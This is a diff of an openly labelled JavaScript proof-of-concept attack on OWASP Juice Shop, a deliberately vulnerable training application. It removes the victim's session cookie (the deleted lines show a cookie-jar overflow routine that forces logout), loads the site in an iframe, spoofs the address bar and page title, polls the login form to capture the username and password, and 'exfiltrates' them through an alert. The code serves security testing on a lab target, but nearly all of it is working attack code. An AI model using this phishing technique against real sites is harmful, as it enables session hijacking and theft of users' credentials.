@@ -51,9 +51,9 @@ async function checkDom() {
 // STEP 2 - PREPARE EXPLOITATION CONTEXT (E.G. (RE)CONFIGURE COOKIES)
 async function startPoc() {
   displayLogMsg('STARTING POC');
-  // CLEAR COOKIE JAR - DISCONNECTS VICTIM USER FROM WEB APPLICATION (IF AUTHENTICATED; CLIENT-SIDE ONLY)
-  cookieJarOverflow();
-  displayLogMsg('JUICE SHOP SESSION COOKIE NAME: ' + juiceShopSessionCookieName)
+  displayLogMsg('JUICE SHOP SESSION COOKIE NAME (TO MONITOR): ' + juiceShopSessionCookieName);
+  // REMOVE SESSION COOKIE (IF APPLICABLE)
+  removeCookie(juiceShopSessionCookieName);
   // SET COOKIES
   //   DISABLE FURTHER POPUPS - WELCOME BANNER
   setCookie('welcomebanner_status', 'dismiss', '/', 1440, '');
@@ -63,21 +63,16 @@ async function startPoc() {
   displayLogMsg('COOKIE CONSENT POPUPS DISABLED');
   return;
 }
-function cookieJarOverflow() {
-  const cookieJarLimit = 400;   // ADJUST, IF REQUIRED
-  let cookiePostfixValid = '=a;';
-  const cookiePostfixInvalid = '=a; expires=Thu, 01 Jan 1970 00:00:01 GMT;';
-  if (location.protocol == 'https:') {
-    cookiePostfixValid += ' Secure';
+function removeCookie(inputCookieName) {
+  // [CASE] COOKIE EXISTS
+  if (doesCookieExist(inputCookieName)) {
+    document.cookie = inputCookieName + '=a; expires=Thu, 01 Jan 1970 00:00:01 GMT;';
+    displayLogMsg('COOKIE REMOVED: ' + inputCookieName);
   }
-  function fillCookieJar(inputCookieJarLimit, inputCookiePostfix) {
-    for(let index=0; index<inputCookieJarLimit; index++) {
-      document.cookie = 'cookie' + index + inputCookiePostfix;
-    }
-  }
-  fillCookieJar(cookieJarLimit, cookiePostfixValid);
-  fillCookieJar(cookieJarLimit, cookiePostfixInvalid);
-  displayLogMsg('COOKIE JAR EMPTIED => GAINED UNAUTHENTICATED CONTEXT');
+}
+function doesCookieExist(inputCookieName) {
+  const cookieExists = (document.cookie.indexOf(inputCookieName) !== -1);
+  return cookieExists;
 }
 function setCookie(inputCookieName, inputCookieValue, inputCookiePath, inputCookieExpiryMinutes, inputCookiePostfix) {
   const cookieExpiry = new Date(+ new Date() + inputCookieExpiryMinutes * 60 * 1000);
@@ -89,7 +84,7 @@ async function executePayload() {
   getUriTitle(juiceShopUriPathLogin)
     .then(result => {
       juiceShopUriLoginTitle = result;
-      displayLogMsg('Login title: ' + juiceShopUriLoginTitle);
+      displayLogMsg('LOGIN PAGE TITLE: ' + juiceShopUriLoginTitle);
     })
     .then(result => {
       // SET WINDOW ADDRESS BAR TO LOGIN PAGE URI
@@ -124,25 +119,26 @@ function addIframeToCurrPage() {
   //   TRIGGER ONCE IFRAME FULLY LOADED
   ifr.addEventListener('load', () => {
     let iframePreviousUri = '';
+    // MONITOR URI CHANGES IN IFRAME'S DOM (NOTE: URI DOES NOT CHANGE IN SRC, BUT IN LOCATION.HREF)
     const observer = new MutationObserver(() => {
       let iframeCurrentUri = ifr.contentDocument.location.href;
-      // [CASE] URI WITHIN IFRAME CHANGED (NOTE: NOT SRC, BUT LOCATION.HREF)
+      // [CASE] URI WITHIN IFRAME CHANGED (LOCATION.HREF)
       if (iframeCurrentUri !== iframePreviousUri) {
         // SET PARENT WINDOW ADDRESS BAR TO CURRENT URI OF IFRAME
         window.history.replaceState(null, null, iframeCurrentUri);
-        displayLogMsg('CONTENT UPDATE - URI: ' + iframeCurrentUri);
+        displayLogMsg('PARENT WINDOW - CONTENT UPDATE - URI: ' + iframeCurrentUri);
         // SET PARENT WINDOW TITLE TO CURRENT TITLE OF IFRAME
         getUriTitle(iframeCurrentUri)
           .then(result => {
             window.top.document.title = result;
-            displayLogMsg('CONTENT UPDATE - TITLE: ' + result);
+            displayLogMsg('PARENT WINDOW - CONTENT UPDATE - TITLE: ' + result);
           });
         // [CASE] INTERVAL MONITOR EXISTS
         if (intervalMonitor) {
           // STOP INTERVAL FROM REPEATING
           clearInterval(intervalMonitor);
           intervalMonitor = null;
-          displayLogMsg('STOPPED TO MONITOR USER ACTIVITY - UNAUTHENTICATED/AUTHENTICATED');
+          displayLogMsg('MONITORING USER ACTIVITY - STOP (UNAUTHENTICATED/AUTHENTICATED)');
         }
         // [CASE] USER IS NOT LOGGED IN
         if (!isUserLoggedIn) {
@@ -158,7 +154,7 @@ function addIframeToCurrPage() {
           if (iframeCurrentUri.split('?')[0] == juiceShopUriLogin) {
             displayLogMsg('USER IS NOT LOGGED IN AND CURRENT URI OF IFRAME IS LOGIN PAGE');
             // KEEP MONITORING USER LOGIN INPUT ACTIVITY
-            displayLogMsg('STARTING TO MONITOR USER ACTIVITY - UNAUTHENTICATED');
+            displayLogMsg('MONITOR USER ACTIVITY - START (UNAUTHENTICATED)');
             intervalMonitor = setInterval(() => {
               // GET HTML CONTENT OF IFRAME
               let ifrHtml = ifr.contentDocument;
@@ -173,7 +169,7 @@ function addIframeToCurrPage() {
         else {
           displayLogMsg('USER IS LOGGED IN');
           // KEEP MONITORING USER LOGOUT ACTIVITY
-          displayLogMsg('STARTING TO MONITOR USER ACTIVITY - AUTHENTICATED');
+          displayLogMsg('MONITOR USER ACTIVITY - START (AUTHENTICATED)');
           intervalMonitor = setInterval(() => {
             // [CASE] USER IS LOGGED IN AND POST-AUTHENTICATION SESSION COOKIE DELETED/DOES NOT EXIST (I.E. USER JUST SUCCESSFULLY LOGGED OUT)
             if ((isUserLoggedIn) && (!doesCookieExist(juiceShopSessionCookieName))) {
@@ -191,10 +187,6 @@ function addIframeToCurrPage() {
     observer.observe(ifr.contentDocument, config);
   });
 }
-function doesCookieExist(inputCookieName) {
-  const cookieExists = (document.cookie.indexOf(inputCookieName) !== -1);
-  return cookieExists;
-}
 async function getLoginCreds(inputIfrHtml) {
   // [CASE] HTML ELEMENTS WITH USERNAME AND PASSWORD FIELDS EXIST IN IFRAME
   if ((inputIfrHtml.getElementById(usernameElementId)) && (inputIfrHtml.getElementById(passwordElementId))) {
@@ -206,7 +198,7 @@ async function getLoginCreds(inputIfrHtml) {
   return;
 }
 async function exfilCreds() {
-  displayLogMsg('EXFILTRATING CREDS: ' + stolenUsername + ':' + stolenPassword);
+  displayLogMsg('EXFILTRATING CREDENTIALS: ' + stolenUsername + ':' + stolenPassword);
   alert('PHISHED JUICE SHOP CREDENTIALS:\n   Username: ' + stolenUsername + '\n   Password: ' + stolenPassword);
 }
 // HARDCODED VALUES
